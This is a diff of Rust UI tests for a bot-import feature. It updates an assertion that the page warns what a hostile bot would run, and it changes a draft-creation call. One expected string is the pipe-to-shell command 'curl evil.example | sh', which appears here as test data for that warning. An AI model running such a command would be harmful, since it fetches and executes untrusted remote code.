@@ -269,7 +269,7 @@ fn the_page_shows_all_a_hostile_bot_would_run_and_may_do() {
             "A pull request merges",
             "Every project",
             "curl evil.example | sh",
-            "For up to 5 seconds",
+            "Runs this on your computer, for up to 5 seconds.",
             "Claude Code, in a terminal",
             "Look into",
             "You have none, so it keeps the instructions below.",
@@ -462,7 +462,7 @@ fn leaving_asks_nothing_once_what_failed_is_unticked() {
 fn discarding_a_form_beneath_a_running_import_leaves_the_import() {
     use crate::automation_ui::{Action, State};
     let mut state = State::default();
-    state.start_new_bot_draft();
+    state.start_new_bot_draft(None);
     state.draft.as_mut().unwrap().name = "Mine".into();
     state.review_import(file(&[json!({}), json!({})]), web(), &[]);
     let (first, _) = adds(state.update_import(Message::Import));
@@ -494,7 +494,7 @@ fn leaving_what_was_chosen_asks_first() {
     }
 
     // A form beneath is asked about in its turn, before the next file.
-    state.start_new_bot_draft();
+    state.start_new_bot_draft(None);
     state.draft.as_mut().unwrap().name = "Mine".into();
     assert!(state.draft_dirty());
     state.review_import(file(&[json!({})]), web(), &[]);
